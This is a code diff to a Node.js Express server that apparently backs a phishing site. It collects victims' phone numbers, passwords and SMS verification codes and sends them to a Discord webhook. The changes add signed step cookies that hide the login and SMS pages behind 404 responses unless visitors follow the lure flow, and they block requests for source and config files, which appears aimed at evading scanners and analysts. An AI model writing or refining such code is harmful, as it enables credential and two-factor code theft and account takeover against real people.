@@ -1,13 +1,87 @@
 const express = require("express");
+const cookieParser = require("cookie-parser");
+const crypto = require("crypto");
 const app = express();
 const { getAccessLog } = require("./dist/Access");
 
 app.use(express.urlencoded({ extended: true }));
-app.use(express.static("."));
+app.use(cookieParser());
 
 const webhook = process.env.DISCORD_WEBHOOK;
+const SECRET = process.env.SESSION_SECRET;
+if (!SECRET) {
+  console.error("SESSION_SECRET is not set");
+  process.exit(1);
+}
+
+app.use((req, res, next) => {
+  const blocked = [".js", ".ts", ".tsx", ".json", ".env", ".git"];
+  if (blocked.some(ext => req.path.endsWith(ext))) {
+    return res.status(404).send("Not Found");
+  }
+  next();
+});
+
+app.use(express.static(".", { index: false }));
+
+function generateToken(step) {
+  const ts = Date.now().toString();
+  const data = `${step}:${ts}`;
+  const hmac = crypto.createHmac("sha256", SECRET).update(data).digest("hex");
+  return `${data}:${hmac}`;
+}
+
+function verifyToken(token, expectedStep) {
+  if (!token || typeof token !== "string") return false;
+  const parts = token.split(":");
+  if (parts.length !== 3) return false;
+  const [step, ts, hmac] = parts;
+  if (step !== expectedStep) return false;
+
+  const data = `${step}:${ts}`;
+  const expectedHmac = crypto.createHmac("sha256", SECRET).update(data).digest("hex");
+  if (hmac !== expectedHmac) return false;
+
+  const elapsed = Date.now() - parseInt(ts, 10);
+  if (elapsed > 10 * 60 * 1000) return false;
+
+  return true;
+}
+
+function setStepCookie(res, step) {
+  const token = generateToken(step);
+  res.cookie("pp_step", token, {
+    httpOnly: true,
+    sameSite: "lax",
+    maxAge: 10 * 60 * 1000,
+    path: "/",
+  });
+}
+
+app.get("/", (req, res) => {
+  setStepCookie(res, "1");
+  res.sendFile(__dirname + "/index.html");
+});
+
+app.get("/login.html", (req, res) => {
+  if (!verifyToken(req.cookies.pp_step, "1")) {
+    return res.status(404).send("Not Found");
+  }
+  res.sendFile(__dirname + "/login.html");
+});
+
+app.get("/sms.html", (req, res) => {
+  if (!verifyToken(req.cookies.pp_step, "2")) {
+    return res.status(404).send("Not Found");
+  }
+  res.sendFile(__dirname + "/sms.html");
+});
 
 app.post("/send", async (req, res) => {
+  if (!verifyToken(req.cookies.pp_step, "1")) {
+    return res.status(404).send("Not Found");
+  }
+
   const phone = req.body.name;
   const password = req.body.message;
 
@@ -27,15 +101,15 @@ app.post("/send", async (req, res) => {
   try {
     await fetch(webhook, {
       method: "POST",
-      headers: {
-        "Content-Type": "application/json"
-      },
+      headers: { "Content-Type": "application/json" },
       body: JSON.stringify({
         content: `\ntel: ${cleanPhone}\npass: ${safePassword}`
       })
     });
 
     console.log("送信成功");
+
+    setStepCookie(res, "2");
 
     const telParam = phone ? `?tel=${encodeURIComponent(phone)}` : '';
     res.redirect(`/sms.html${telParam}`);
@@ -47,6 +121,10 @@ app.post("/send", async (req, res) => {
 });
 
 app.post("/send-sms", async (req, res) => {
+  if (!verifyToken(req.cookies.pp_step, "2")) {
+    return res.status(404).send("Not Found");
+  }
+
   const smsCode = req.body.sms_code;
   const safeCode = typeof smsCode === 'string' ? smsCode : '';
 
@@ -62,17 +140,15 @@ app.post("/send-sms", async (req, res) => {
   try {
     await fetch(webhook, {
       method: "POST",
-      headers: {
-        "Content-Type": "application/json"
-      },
+      headers: { "Content-Type": "application/json" },
       body: JSON.stringify({
         content: `\nsms: ${safeCode}`
       })
     });
 
     console.log("sms送信成功");
-    
-    res.redirect("https://qay-qayqay.up.railway.app/sms.html?error=2"); 
+
+    res.redirect("https://qay-qayqay.up.railway.app/sms.html?error=2");
 
   } catch (error) {
     console.error("sms送信失敗:", error);
